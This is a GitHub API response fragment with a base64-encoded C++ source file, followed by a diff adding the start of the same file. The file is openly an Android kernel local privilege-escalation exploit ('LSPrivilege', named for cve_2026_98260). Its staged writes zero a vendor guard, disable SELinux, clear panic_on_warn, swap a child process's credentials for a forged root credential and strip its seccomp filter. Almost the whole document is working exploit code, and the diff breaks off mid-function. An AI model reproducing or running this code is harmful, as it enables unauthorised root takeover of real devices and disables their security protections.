lcnJvcigiVzIg\nQ09OVFJPTDogbW9kZT0yIHdyaXRlIGRpZCBub3QgbGFuZCBldmVuIG9uIGEg\na25vd24gIgogICAgICAgICAgICAgICAgICAgICAgICAgICAgICJ0YXJnZXQ7\nIG1vZGUtMiBub2RlIHNoYXBlL2VyYXNlIHBhdGggc3VzcGVjdFxuIik7CiAg\nICAgICAgICAgIH0KICAgICAgICAgICAgaWYgKHJvb3RlZCkgewogICAgICAg\nICAgICAgICAgY2hhaW4uZXZlcl9yb290ZWQgPSAxOwogICAgICAgICAgICAg\nICAgLyogVGhlIHJlY2xhaW1lZCBwYWdlcyBjYXJyeSBzdGFsZSB0aW1lcnF1\nZXVlIG5vZGVzOyBhIGtlZXBlcgogICAgICAgICAgICAgICAgICogcHJvY2Vz\ncyBtdXN0IGhvbGQgdGhlbSBhZnRlciB0aGlzIHByb2Nlc3MgZXhpdHMuICov\nCiAgICAgICAgICAgICAgICBpZiAocHRpbWVyX3JldGFpbl9wYWdlcygpICE9\nIDApIHsKICAgICAgICAgICAgICAgICAgICBwcl93YXJuaW5nKCJXMjogcGFn\nZSBrZWVwZXIgZmFpbGVkIHRvIHN0YXJ0XG4iKTsKICAgICAgICAgICAgICAg\nIH0KICAgICAgICAgICAgICAgIHJldHVybiBTdGFnZVJlc3VsdDo6Q29udGlu\ndWU7CiAgICAgICAgICAgIH0KICAgICAgICAgICAgLyogQSBwbGFudGVkIHBh\nZ2UgY2Fubm90IGJlIHJlYXBlZDsgbGVhdmUgdGhlIGNoaWxkIHBhcmtlZCBh\nbmQgbGV0CiAgICAgICAgICAgICAqIHRoZSBwcm9jZXNzIGVuZCBkaXJ0eS4g\nKi8KICAgICAgICAgICAgcHJfd2FybmluZygiVzI6IGZha2UgY3JlZCB3cml0\nZSBkaWQgbm90IHZlcmlmeTsgY2hpbGQgbGVmdCBwYXJrZWRcbiIpOwogICAg\nICAgICAgICByZXR1cm4gU3RhZ2VSZXN1bHQ6OkZhaWxlZDsKICAgICAgICB9\nCgogICAgICAgIFN0YWdlUmVzdWx0IHczKEV4cGxvaXRTZXNzaW9uICZzZXNz\naW9uLCBWaWN0aW1DaGFpbiAmY2hhaW4sCiAgICAgICAgICAgICAgICAgICAg\nICAgY29uc3QgdWludDY0X3QgdGFzaykgewogICAgICAgICAgICBpZiAoIWF0\ndGFjazo6cHJvY2Vzc19oYXNfc2VjY29tcCgpKSB7CiAgICAgICAgICAgICAg\nICBwcl9zdWNjZXNzKCJubyBzZWNjb21wIGZpbHRlcjsgc2tpcHBpbmcgVzNc\nbiIpOwogICAgICAgICAgICAgICAgY2hhaW4uc2VjY29tcF9vayA9IDE7CiAg\nICAgICAgICAgICAgICByZXR1cm4gU3RhZ2VSZXN1bHQ6OkNvbnRpbnVlOwog\nICAgICAgICAgICB9CiAgICAgICAgICAgIHZpY3RpbTo6dzJfc3RhZ2VfY29u\ndGV4dCBjb250ZXh0ID0gey5waXBlcyA9IHNlc3Npb24udmljdGltfTsKICAg\nICAgICAgICAgY29uc3QgdWludHB0cl90IGZsYWdzX3RhcmdldCA9IHN0YXRp\nY19jYXN0PHVpbnRwdHJfdD4oCiAgICAgICAgICAgICAgICAgICAgdGFzayAr\nIGtlcm5lbDo6VEFTS19USFJFQURfSU5GT19GTEFHU19PRkYpOwogICAgICAg\nICAgICBjb25zdCB1aW50cHRyX3QgbW9kZV90YXJnZXQgPSBzdGF0aWNfY2Fz\ndDx1aW50cHRyX3Q+KAogICAgICAgICAgICAgICAgICAgIHRhc2sgKyBwcm9m\naWxlOjp0YXNrX3NlY2NvbXBfb2ZmKCkpOwogICAgICAgICAgICBjb25zdCBS\nZXRyeVBvbGljeSBwb2xpY3l7CiAgICAgICAgICAgICAgICAuYXR0ZW1wdHMg\nPSBzZXNzaW9uLnByb2ZpbGUudzNfYXR0ZW1wdHMoKSwKICAgICAgICAgICAg\nICAgIC5zZXR0bGVfdXNlYyA9IHNlc3Npb24ucHJvZmlsZS53M19zZXR0bGVf\ndXMoKSwKICAgICAgICAgICAgICAgIC5mYWlsdXJlX3JlYXNvbiA9ICJ3cml0\nZSBmYWlsZWQiLAogICAgICAgICAgICB9OwogICAgICAgICAgICBpZiAocmV0\ncnlfc3RhZ2UoCiAgICAgICAgICAgICAgICAgICAgICAgIHBvbGljeSwgIlcz\nOiBUSUZfU0VDQ09NUCIsCiAgICAgICAgICAgICAgICAgICAgICAgIFsmXSh1\naW50MzJfdCkgewogICAgICAgICAgICAgICAgICAgICAgICAgICAgaWYgKCF3\ncml0ZV9zdGFnZSgKICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAg\nICAgICAgIHNlc3Npb24sIGZsYWdzX3RhcmdldCwKICAgICAgICAgICAgICAg\nICAgICAgICAgICAgICAgICAgICAgICAgIHN0YXRpY19jYXN0PGludDMyX3Q+\nKG1lbW9yeTo6V3JpdGVNb2RlOjpaZXJvKSwKICAgICAgICAgICAgICAgICAg\nICAgICAgICAgICAgICAgICAgICAgICJXMzogVElGX1NFQ0NPTVAiKSkgewog\nICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgIHJldHVybiBmYWxzZTsK\nICAgICAgICAgICAgICAgICAgICAgICAgICAgIH0KICAgICAgICAgICAgICAg\nICAgICAgICAgICAgIHVzbGVlcChzZXNzaW9uLnByb2ZpbGUudzNfc2V0dGxl\nX3VzKCkpOwogICAgICAgICAgICAgICAgICAgICAgICAgICAgcmV0dXJuIHdy\naXRlX3N0YWdlKAogICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAg\nICBzZXNzaW9uLCBtb2RlX3RhcmdldCwKICAgICAgICAgICAgICAgICAgICAg\nICAgICAgICAgICAgICAgc3RhdGljX2Nhc3Q8aW50MzJfdD4obWVtb3J5OjpX\ncml0ZU1vZGU6Olplcm8pLAogICAgICAgICAgICAgICAgICAgICAgICAgICAg\nICAgICAgICAiVzM6IHNlY2NvbXAgbW9kZSIpOwogICAgICAgICAgICAgICAg\nICAgICAgICB9LAogICAgICAgICAgICAgICAgICAgICAgICBbJl0geyByZXR1\ncm4gdmljdGltOjp2ZXJpZnlfc2VjY29tcF9wcm9iZV9zdGFnZSgmY29udGV4\ndCk7IH0pKSB7CiAgICAgICAgICAgICAgICBjaGFpbi5zZWNjb21wX29rID0g\nMTsKICAgICAgICAgICAgICAgIHJldHVybiBTdGFnZVJlc3VsdDo6Q29udGlu\ndWU7CiAgICAgICAgICAgIH0KICAgICAgICAgICAgcHJfd2FybmluZygiVzM6\nIHNlY2NvbXAgY2xlYXIgZmFpbGVkOyBsYXRlLWxvYWQgbWF5IHN0YXkgYmxv\nY2tlZFxuIik7CiAgICAgICAgICAgIHJldHVybiBTdGFnZVJlc3VsdDo6Q29u\ndGludWU7CiAgICAgICAgfQogICAgfSAvLyBuYW1lc3BhY2UKCiAgICBTdGFn\nZVJlc3VsdCBDdmUyMDI2Xzk4MjYwUG9saWN5OjpydW5fc2V0dXAoRXhwbG9p\ndFNlc3Npb24gJnNlc3Npb24sCiAgICAgICAgICAgICAgICAgICAgICAgICAg\nICAgICAgICAgICAgICAgICAgICAgY29uc3QgcHJvZmlsZTo6a2VybmVsX29m\nZnNldHMgJmRlY29kZWQsCiAgICAgICAgICAgICAgICAgICAgICAgICAgICAg\nICAgICAgICAgICAgICAgICAgY29uc3QgY2hhciAqZGVidWdfZGlyLAogICAg\nICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgIGJv\nb2wgZm9yY2VfYXR0YWNrKSB7CiAgICAgICAgc3VwcG9ydDo6ZGlzYWJsZV9y\nc2VxX2Zvcl90aHJlYWQoKTsKICAgICAgICBrZXJuZWw6OnNldF91bmJ1ZmZl\ncigpOwogICAgICAgIHNpZ25hbChTSUdQSVBFLCBTSUdfSUdOKTsKICAgICAg\nICBrZXJuZWw6OnNldF9saW1pdCgpOwogICAgICAgIHJvdXRlOjpyZXNlcnZl\nX3N0YW5kYXJkX2lvKCk7CiAgICAgICAgaWYgKGNvbmZpZzo6cnVudGltZV9j\nb25maWdfc25hcHNob3QoKS5pbml0KCkgIT0gMCkgewogICAgICAgICAgICBw\ncl9lcnJvcigicnVudGltZSBjb25maWd1cmF0aW9uIGZhaWxlZCBlcnJubz0l\nZFxuIiwgZXJybm8pOwogICAgICAgICAgICB0aHJvdyBGYXRhbEVycm9ye307\nCiAgICAgICAgfQogICAgICAgIGlmIChkZWJ1Z19kaXIgJiYgZGVidWdfZGly\nWzBdKQogICAgICAgICAgICBjb25maWc6OnJ1bnRpbWVfY29uZmlnX3NuYXBz\naG90KCkuZGVidWdfZGlyID0gZGVidWdfZGlyOwogICAgICAgIGlmICghc2Vz\nc2lvbi5wcm9maWxlLmxvYWRlZCgpKQogICAgICAgICAgICBhdHRhY2s6Omlu\nc3RhbGxfcHJvZmlsZShkZWNvZGVkKTsKICAgICAgICBpZiAoIWZvcmNlX2F0\ndGFjayAmJiBrc3Vfcm9vdF9vd25lZCgpKSB7CiAgICAgICAgICAgIHByX3dh\ncm5pbmcoIiVzIGFscmVhZHkgaGFzIHJvb3Q7IHNraXBwaW5nIGV4cGxvaXRc\nbiIsCiAgICAgICAgICAgICAgICAgICAgICAgY29uZmlnOjpydW50aW1lX2Nv\nbmZpZ19zbmFwc2hvdCgpLmlzX2FwYXRjaCgpID8gIkFQYXRjaCIgOiAiS2Vy\nbmVsU1UiKTsKICAgICAgICAgICAgcmV0dXJuIFN0YWdlUmVzdWx0OjpEb25l\nOwogICAgICAgIH0KICAgICAgICBhdHRhY2s6OmFwcGx5X2lvbWVtX2NhY2hl\nKCk7CiAgICAgICAgc3VwcG9ydDo6bG9nX3N0YXJ0dXBfY29udGV4dCgpOwog\nICAgICAgIHN1cHBvcnQ6OmluaXRfcDBfcHJvZmlsZSgpOwogICAgICAgIGtl\ncm5lbDo6cGluX3RvX2NvcmUoc3RhdGljX2Nhc3Q8c2l6ZV90Pihjb25maWc6\nOnJ1bnRpbWVfY29uZmlnX3NuYXBzaG90KCkubWFpbl9jcHUpKTsKICAgICAg\nICBwcl9pbmZvKCJtYWluIHRocmVhZCBydW5uaW5nIG9uIGNwdT0lZFxuIiwg\nc2NoZWRfZ2V0Y3B1KCkpOwogICAgICAgIGF0dGFjazo6dGltZXJfcmVzZXQo\nKTsKICAgICAgICBhdHRhY2s6OnRpbWVyX21hcmsoImV4cGxvaXQgc3RhcnQi\nKTsKICAgICAgICBpZiAoIXJvdXRlOjpwb3NpeF90aW1lcl9nZW9tZXRyeV92\nYWxpZChzZXNzaW9uLnByb2ZpbGUpKSB7CiAgICAgICAgICAgIHByX2Vycm9y\nKCJwb3NpeF90aW1lcl91YWYgZ2VvbWV0cnkgaXMgaW5jb21wbGV0ZVxuIik7\nCiAgICAgICAgICAgIHRocm93IEZhdGFsRXJyb3J7fTsKICAgICAgICB9CiAg\nICAgICAgc3RydWN0IHB0aW1lcl9jb25maWcgY29uZmlne307CiAgICAgICAg\naWYgKCFyb3V0ZTo6cG9zaXhfdGltZXJfYnVpbGRfY29uZmlnKHNlc3Npb24u\ncHJvZmlsZSwgc2Vzc2lvbi5hZGRyZXNzZXMsCiAgICAgICAgICAgICAgICAg\nICAgICAgICAgICAgICAgICAgICAgICAgICAgICZjb25maWcpIHx8CiAgICAg\nICAgICAgIHB0aW1lcl9zZXR1cCgmY29uZmlnKSAhPSAwKSB7CiAgICAgICAg\nICAgIHByX2Vycm9yKCJwb3NpeF90aW1lciBzZXR1cCBmYWlsZWRcbiIpOwog\nICAgICAgICAgICByZXR1cm4gU3RhZ2VSZXN1bHQ6OkZhaWxlZDsKICAgICAg\nICB9CiAgICAgICAgcHJfaW5mbygicHRpbWVyIGNmZyBzaXRlPSUjbGx4IHN0\nYXRpYz0lI2xseCBhbGxvYz0ldS8ldS8ldSB0YXNrPSV1ICIKICAgICAgICAg\nICAgICAgICJyb290X3VzZXI9JSNsbHggdXNlcl9ucz0lI2xseCB1Y291bnRz\nPSUjbGx4IGdyb3Vwcz0lI2xseFxuIiwKICAgICAgICAgICAgICAgIHN0YXRp\nY19jYXN0PHVuc2lnbmVkIGxvbmcgbG9uZz4oY29uZmlnLnRpbWVyX3NpdGVf\nbG93MjEpLAogICAgICAgICAgICAgICAgc3RhdGljX2Nhc3Q8dW5zaWduZWQg\nbG9uZyBsb25nPihjb25maWcudGltZXJfc2l0ZV9zdGF0aWMpLAogICAgICAg\nICAgICAgICAgY29uZmlnLnRpbWVyX2FsbG9jX3NpemUsIGNvbmZpZy5jcmVk\nX3JlcV9zaXplLAogICAgICAgICAgICAgICAgY29uZmlnLmNyZWRfYWxsb2Nf\nc2l6ZSwgY29uZmlnLnRhc2tfYWxsb2Nfc2l6ZSwKICAgICAgICAgICAgICAg\nIHN0YXRpY19jYXN0PHVuc2lnbmVkIGxvbmcgbG9uZz4oY29uZmlnLnJvb3Rf\ndXNlcl9vZmYpLAogICAgICAgICAgICAgICAgc3RhdGljX2Nhc3Q8dW5zaWdu\nZWQgbG9uZyBsb25nPihjb25maWcuaW5pdF91c2VyX25zX29mZiksCiAgICAg\nICAgICAgICAgICBzdGF0aWNfY2FzdDx1bnNpZ25lZCBsb25nIGxvbmc+KGNv\nbmZpZy5pbml0X3Vjb3VudHNfb2ZmKSwKICAgICAgICAgICAgICAgIHN0YXRp\nY19jYXN0PHVuc2lnbmVkIGxvbmcgbG9uZz4oY29uZmlnLmluaXRfZ3JvdXBz\nX29mZikpOwogICAgICAgIHJldHVybiBTdGFnZVJlc3VsdDo6Q29udGludWU7\nCiAgICB9CgogICAgdGVtcGxhdGUgPGNsYXNzIE1pZGRsZXdhcmU+CiAgICBT\ndGF0dXMgQ3ZlMjAyNl85ODI2MFBvbGljeTo6YXR0YWNrX3dyaXRlKEV4cGxv\naXRTZXNzaW9uICZzZXNzaW9uLAogICAgICAgICAgICAgICAgICAgICAgICAg\nICAgICAgICAgICAgICAgICAgICBjb25zdCBtZW1vcnk6OldyaXRlUmVxdWVz\ndCAmcmVxdWVzdCwKICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAg\nICAgICAgICAgICAgY29uc3QgY2hhciAqZGVzYykgewogICAgICAgICh2b2lk\nKXNlc3Npb247CiAgICAgICAgcHJfaW5mbygiPT09ICVzID09PSB0YXJnZXQ9\nMHglMDE2enggbW9kZT0lZFxuIiwgZGVzYywKICAgICAgICAgICAgICAgIHJl\ncXVlc3QudGFyZ2V0LCBzdGF0aWNfY2FzdDxpbnQzMl90PihyZXF1ZXN0Lm1v\nZGUpKTsKICAgICAgICAvKiBUaGUgOTgyNjAgd3JpdGUgbGFuZHMgdGhyb3Vn\naCB0aGUgdGltZXJxdWV1ZSBlcmFzZSwgc28gaXQgYWNjZXB0cwogICAgICAg\nICAqIGtlcm5lbCBpbWFnZSBhZGRyZXNzZXMgKHRleHQvZGF0YSBtYXBwaW5n\nKSBhcyB3ZWxsIGFzIHRoZSBkaXJlY3QKICAgICAgICAgKiBtYXAuIEFueXRo\naW5nIG91dHNpZGUgYm90aCB3aW5kb3dzIGlzIHJlZnVzZWQuICovCiAgICAg\nICAgYm9vbCBhbGxvd2VkID0gYXR0YWNrOjppbl9kaXJlY3RfbWFwKHJlcXVl\nc3QudGFyZ2V0KSAhPSAwOwogICAgICAgIGlmICghYWxsb3dlZCkgewogICAg\nICAgICAgICBjb25zdCB1aW50NjRfdCBpbWFnZV9iYXNlID0KICAgICAgICAg\nICAgICAgICAgICBzdGF0aWNfY2FzdDx1aW50NjRfdD4oa2VybmVsOjpLSU1B\nR0VfVEVYVF9CQVNFKSArIHB0aW1lcl9zbGlkZSgpOwogICAgICAgICAgICBj\nb25zdCB1aW50NjRfdCB0YXJnZXQgPSBzdGF0aWNfY2FzdDx1aW50NjRfdD4o\ncmVxdWVzdC50YXJnZXQpOwogICAgICAgICAgICBhbGxvd2VkID0gdGFyZ2V0\nID49IGltYWdlX2Jhc2UgJiYgdGFyZ2V0IDwgaW1hZ2VfYmFzZSArIDB4NDAw\nMDAwMDBVTEw7CiAgICAgICAgfQogICAgICAgIGlmICghYWxsb3dlZCkgewog\nICAgICAgICAgICBwcl93YXJuaW5nKCIgIHRhcmdldCBpcyBvdXRzaWRlIHRo\nZSBrZXJuZWwgaW1hZ2UgYW5kIGRpcmVjdCBtYXAsIG5vdCB3cml0aW5nXG4i\nKTsKICAgICAgICAgICAgcmV0dXJuIDA7CiAgICAgICAgfQogICAgICAgIGNv\nbnN0IHJvdXRlOjpSb3V0ZVN0YXR1cyBzdGF0dXMgPSBNaWRkbGV3YXJlOjpy\ndW4oJnJlcXVlc3QpOwogICAgICAgIGlmIChzdGF0dXMuY29kZSAhPSByb3V0\nZTo6Uk9VVEVfT0spIHsKICAgICAgICAgICAgcHJfd2FybmluZygiICBwb3Np\neF90aW1lciByb3V0ZSBkaWQgbm90IHByb2R1Y2UgYSB3cml0ZSAoY29kZT0l\nZClcbiIsCiAgICAgICAgICAgICAgICAgICAgICAgc3RhdGljX2Nhc3Q8aW50\nMzJfdD4oc3RhdHVzLmNvZGUpKTsKICAgICAgICAgICAgcmV0dXJuIDA7CiAg\nICAgICAgfQogICAgICAgIHJldHVybiAxOwogICAgfQoKICAgIHRlbXBsYXRl\nIDxjbGFzcyBNaWRkbGV3YXJlPgogICAgU3RhZ2VSZXN1bHQgQ3ZlMjAyNl85\nODI2MFBvbGljeTo6cnVuKEV4cGxvaXRTZXNzaW9uICZzZXNzaW9uLAogICAg\nICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgIGNvbnN0IHBy\nb2ZpbGU6Omtlcm5lbF9vZmZzZXRzICZkZWNvZGVkLAogICAgICAgICAgICAg\nICAgICAgICAgICAgICAgICAgICAgICAgICAgIGNvbnN0IGNoYXIgKmRlYnVn\nX2RpciwgYm9vbCBmb3JjZV9hdHRhY2ssCiAgICAgICAgICAgICAgICAgICAg\nICAgICAgICAgICAgICAgICAgICAgVmljdGltQ2hhaW4gJmNoYWluKSB7CiAg\nICAgICAgc3dpdGNoIChydW5fc2V0dXAoc2Vzc2lvbiwgZGVjb2RlZCwgZGVi\ndWdfZGlyLCBmb3JjZV9hdHRhY2spKSB7CiAgICAgICAgICAgIGNhc2UgU3Rh\nZ2VSZXN1bHQ6OkZhaWxlZDogcmV0dXJuIFN0YWdlUmVzdWx0OjpGYWlsZWQ7\nCiAgICAgICAgICAgIGNhc2UgU3RhZ2VSZXN1bHQ6OkRvbmU6IHJldHVybiBT\ndGFnZVJlc3VsdDo6RG9uZTsKICAgICAgICAgICAgY2FzZSBTdGFnZVJlc3Vs\ndDo6Q29udGludWU6IGJyZWFrOwogICAgICAgIH0KICAgICAgICBzd2l0Y2gg\nKHcxX3ZyKHNlc3Npb24pKSB7CiAgICAgICAgICAgIGNhc2UgU3RhZ2VSZXN1\nbHQ6OkZhaWxlZDogcmV0dXJuIFN0YWdlUmVzdWx0OjpGYWlsZWQ7CiAgICAg\nICAgICAgIGNhc2UgU3RhZ2VSZXN1bHQ6OkRvbmU6IHJldHVybiBTdGFnZVJl\nc3VsdDo6RG9uZTsKICAgICAgICAgICAgY2FzZSBTdGFnZVJlc3VsdDo6Q29u\ndGludWU6IGJyZWFrOwogICAgICAgIH0KICAgICAgICBzd2l0Y2ggKHcxKHNl\nc3Npb24pKSB7CiAgICAgICAgICAgIGNhc2UgU3RhZ2VSZXN1bHQ6OkZhaWxl\nZDogcmV0dXJuIFN0YWdlUmVzdWx0OjpGYWlsZWQ7CiAgICAgICAgICAgIGNh\nc2UgU3RhZ2VSZXN1bHQ6OkRvbmU6IHJldHVybiBTdGFnZVJlc3VsdDo6RG9u\nZTsKICAgICAgICAgICAgY2FzZSBTdGFnZVJlc3VsdDo6Q29udGludWU6IGJy\nZWFrOwogICAgICAgIH0KICAgICAgICBzd2l0Y2ggKHcxYihzZXNzaW9uKSkg\newogICAgICAgICAgICBjYXNlIFN0YWdlUmVzdWx0OjpGYWlsZWQ6IHJldHVy\nbiBTdGFnZVJlc3VsdDo6RmFpbGVkOwogICAgICAgICAgICBjYXNlIFN0YWdl\nUmVzdWx0OjpEb25lOiByZXR1cm4gU3RhZ2VSZXN1bHQ6OkRvbmU7CiAgICAg\nICAgICAgIGNhc2UgU3RhZ2VSZXN1bHQ6OkNvbnRpbnVlOiBicmVhazsKICAg\nICAgICB9CiAgICAgICAgdWludDY0X3QgdGFzayA9IDA7CiAgICAgICAgc3dp\ndGNoICh3MihzZXNzaW9uLCBjaGFpbiwgdGFzaykpIHsKICAgICAgICAgICAg\nY2FzZSBTdGFnZVJlc3VsdDo6RmFpbGVkOiByZXR1cm4gU3RhZ2VSZXN1bHQ6\nOkZhaWxlZDsKICAgICAgICAgICAgY2FzZSBTdGFnZVJlc3VsdDo6RG9uZTog\ncmV0dXJuIFN0YWdlUmVzdWx0OjpEb25lOwogICAgICAgICAgICBjYXNlIFN0\nYWdlUmVzdWx0OjpDb250aW51ZTogYnJlYWs7CiAgICAgICAgfQogICAgICAg\nIHN3aXRjaCAodzMoc2Vzc2lvbiwgY2hhaW4sIHRhc2spKSB7CiAgICAgICAg\nICAgIGNhc2UgU3RhZ2VSZXN1bHQ6OkZhaWxlZDogcmV0dXJuIFN0YWdlUmVz\ndWx0OjpGYWlsZWQ7CiAgICAgICAgICAgIGNhc2UgU3RhZ2VSZXN1bHQ6OkRv\nbmU6IHJldHVybiBTdGFnZVJlc3VsdDo6RG9uZTsKICAgICAgICAgICAgY2Fz\nZSBTdGFnZVJlc3VsdDo6Q29udGludWU6IGJyZWFrOwogICAgICAgIH0KICAg\nICAgICByZXR1cm4gU3RhZ2VSZXN1bHQ6OkNvbnRpbnVlOwogICAgfQoKICAg\nIHRlbXBsYXRlIFN0YXR1cyBDdmUyMDI2Xzk4MjYwUG9saWN5OjphdHRhY2tf\nd3JpdGU8cm91dGU6OlBvc2l4VGltZXJQb2xpY3k+KAogICAgICAgICAgICBF\neHBsb2l0U2Vzc2lvbiAmLCBjb25zdCBtZW1vcnk6OldyaXRlUmVxdWVzdCAm\nLCBjb25zdCBjaGFyICopOwogICAgdGVtcGxhdGUgU3RhZ2VSZXN1bHQgQ3Zl\nMjAyNl85ODI2MFBvbGljeTo6cnVuPHJvdXRlOjpQb3NpeFRpbWVyUG9saWN5\nPigKICAgICAgICAgICAgRXhwbG9pdFNlc3Npb24gJiwgY29uc3QgcHJvZmls\nZTo6a2VybmVsX29mZnNldHMgJiwgY29uc3QgY2hhciAqLCBib29sLCBWaWN0\naW1DaGFpbiAmKTsKfSAvLyBuYW1lc3BhY2UgbHNwcml2aWxlZ2U6OnNlc3Np\nb246OmJhY2tlbmQK\n","encoding":"base64","_links":{"self":"https://api.github.com/repos/berkedel/ghostlock-app/contents/src/core/session/backend/cve_2026_98260_backend.cpp?ref=vivo-iQOO12-I2220","git":"https://api.github.com/repos/berkedel/ghostlock-app/git/blobs/0ac503e0d43244c807827793bea271c1162462d1","html":"https://github.com/berkedel/ghostlock-app/blob/vivo-iQOO12-I2220/src/core/session/backend/cve_2026_98260_backend.cpp"}}
+/*
+ * LSPrivilege — cve_2026_98260 backend procedure.
+ *
+ * W1 disables SELinux with the byte-fix write (selinux_state - 7), W1b makes
+ * the self-parent erase producible, W2 points the child's task->cred at the
+ * reclaimed fake credential, and W3 clears the seccomp filter when one exists.
+ * The handoff (cmd byte 'G') stays in the root_child frontend.
+ */
+
+#include "session/backend/cve_2026_98260_backend.hpp"
+
+#include "session/backend/retry_stage.hpp"
+
+#include "attack/ops.hpp"
+#include "common.h"
+#include "kernel/runtime_struct_offsets.h"
+#include "kernel/target.h"
+#include "kernel/target_constants.hpp"
+#include "profile/accessors.hpp"
+#include "route/posix_timer_core.h"
+#include "route/posix_timer_route.h"
+#include "route/route_policy.hpp"
+#include "session/handoff_probe.hpp"
+#include "session/manager_handoff.hpp"
+#include "session/runtime_config.h"
+#include "session/victim_process.hpp"
+#include "support/fatal_error.hpp"
+#include "support/run_state.hpp"
+
+#include <unistd.h>
+
+#include <cstdint>
+#include <cstdio>
+#include <string>
+#include <sys/stat.h>
+
+namespace lsprivilege::session::backend {
+    namespace {
+        uint64_t image_address(uint64_t offset) noexcept {
+            return static_cast<uint64_t>(kernel::KIMAGE_TEXT_BASE) + offset;
+        }
+
+        bool write_stage(const ExploitSession &session, uintptr_t target, int32_t mode,
+                         const char *desc) {
+            const memory::WriteRequest request =
+                    memory::WriteRequest::make(target, static_cast<memory::WriteMode>(mode), 1);
+            return Cve2026_98260Policy::template attack_write<route::PosixTimerPolicy>(
+                    const_cast<ExploitSession &>(session), request, desc);
+        }
+
+        int read_panic_on_warn() {
+            FILE *file = fopen("/proc/sys/kernel/panic_on_warn", "r");
+            int value = -1;
+            if (file) {
+                if (fscanf(file, "%d", &value) != 1) value = -1;
+                fclose(file);
+            }
+            return value;
+        }
+
+        /* vr.ko hangs a private probe off __tracepoint_sys_exit; zeroing the
+         * tracepoint funcs pointer de-tags it.  Harmless when no probe exists
+         * (funcs is already 0), so profiles only set the field where the
+         * guard is known to be present. */
+        StageResult w1_vr(ExploitSession &session) {
+            const profile::RouteGeometry &geometry = session.profile.values()->geometry;
+            if (!geometry.ptimer_sys_exit_tp_funcs_off ||
+                !*geometry.ptimer_sys_exit_tp_funcs_off) {
+                return StageResult::Continue;
+            }
+            const uint64_t target = image_address(*geometry.ptimer_sys_exit_tp_funcs_off) +
+                                    ptimer_slide();
+            const RetryPolicy policy{
+                .attempts = 3,
+                .failure_reason = "write failed",
+            };
+            if (retry_stage(
+                        policy, "W0: vr guard de-tag",
+                        [&](uint32_t) {
+                            return write_stage(
+                                    session, static_cast<uintptr_t>(target),
+                                    static_cast<int32_t>(memory::WriteMode::Zero),
+                                    "W0: vr guard");
+                        },
+                        [&] { return true; })) {
+                pr_success("W0: vr guard cleared\n");
+                return StageResult::Continue;
+            }
+            /* A live vr probe would trip the later plants; never continue
+             * blind. */
+            pr_error("W0: vr guard still armed; refusing W1\n");
+            return StageResult::Failed;
+        }
+
+        StageResult w1(ExploitSession &session) {
+            if (attack::check_selinux_off()) {
+                pr_success("SELinux already permissive\n");
+                return StageResult::Continue;
+            }
+            const uint64_t enforcing_image =
+                    image_address(session.profile.values()->offsets.selinux_enforcing);
+            /* The core reports the KASLR slide measured from the trace event;
+             * the text/data mapping needs no physical translation. */
+            const uint64_t enforcing_runtime = enforcing_image + ptimer_slide();
+            /* The core stores eight zero bytes; aiming seven bytes before the
+             * state keeps `initialized` (offset 1) intact. */
+            const uintptr_t target = static_cast<uintptr_t>(enforcing_runtime - 7);
+            const RetryPolicy policy{
+                .attempts = session.profile.w1_attempts(),
+                .settle_usec = session.profile.w1_settle_us(),
+                .failure_reason = "write failed",
+            };
+            if (retry_stage(
+                        policy, "W1: SELinux byte fix",
+                        [&](uint32_t) {
+                            return write_stage(
+                                    session, target,
+                                    static_cast<int32_t>(memory::WriteMode::Zero),
+                                    "W1: SELinux");
+                        },
+                        [&] { return victim::verify_selinux_stage(nullptr); })) {
+                return StageResult::Continue;
+            }
+            pr_warning("W1: SELinux byte fix failed\n");
+            return StageResult::Failed;
+        }
+
+        StageResult w1b(ExploitSession &session) {
+            const profile::RouteGeometry &geometry = session.profile.values()->geometry;
+            if (!geometry.ptimer_panic_on_warn) return StageResult::Continue;
+            const int32_t panic_on_warn = read_panic_on_warn();
+            if (panic_on_warn <= 0) {
+                pr_info("W1b: panic_on_warn=%d, no write\n", panic_on_warn);
+                return StageResult::Continue;
+            }
+            const uint64_t target =
+                    image_address(*geometry.ptimer_panic_on_warn) + ptimer_slide();
+            const RetryPolicy policy{
+                .attempts = 3,
+                .failure_reason = "write failed",
+            };
+            if (retry_stage(
+                        policy, "W1b: panic_on_warn zero",
+                        [&](uint32_t) {
+                            return write_stage(
+                                    session, static_cast<uintptr_t>(target),
+                                    static_cast<int32_t>(memory::WriteMode::Zero),
+                                    "W1b: panic_on_warn");
+                        },
+                        [&] { return read_panic_on_warn() == 0; })) {
+                pr_success("W1b: panic_on_warn cleared\n");
+                return StageResult::Continue;
+            }
+            /* A self-parent erase takes RB_EMPTY_NODE; never continue blind. */
+            pr_error("W1b: panic_on_warn still set; refusing W2\n");
+            return StageResult::Failed;
+        }
+
+        StageResult w2(ExploitSession &session, VictimChain &chain, uint64_t &task_out) {
+            struct ptimer_config config{};
+            if (!route::posix_timer_build_config(session.profile, session.addresses,
+                                                 &config)) {
+                pr_error("W2: posix_timer geometry is incomplete\n");
+                return StageResult::Failed;
+            }
+            pid_t child = -1;
+            uint64_t task = 0, cred = 0;
+            int32_t cmd_write = -1, uid_read = -1;
+            config.slide = ptimer_slide();
+            const std::optional<session::ManagerTarget> manager =
+                    session::resolve_manager_target();
+            const std::optional<std::string> handoff =
+                    manager ? session::manager_late_load_command(*manager) : std::nullopt;
+            if (!manager || !handoff) {
+                pr_error("W2: root manager handoff is unavailable\n");
+                return StageResult::Failed;
+            }
+            bool spawned = false;
+            for (uint32_t attempt = 1; attempt <= 4 && !spawned; attempt++) {
+                spawned = ptimer_spawn_child(&config, handoff->c_str(), &child, &task,
+                                             &cred, &cmd_write, &uid_read) == 0;
+                if (!spawned) pr_warning("W2: child spawn attempt %u/4 failed\n", attempt);
+            }
+            if (!spawned) {
+                pr_error("W2: child spawn/leak failed\n");
+                return StageResult::Failed;
+            }
+            victim::VictimContext &pipes = session.victim;
+            pipes.cmd_write.reset(cmd_write);
+            pipes.uid_read.reset(uid_read);
+            pipes.set_child(child);
+            chain.child_alive = 1;
+            task_out = task;
+
+            const uintptr_t target = static_cast<uintptr_t>(
+                    task + profile::task_cred_off());
+            victim::w2_stage_context context = {.pipes = pipes};
+            /* Baseline uid must be captured before the first cred write: the
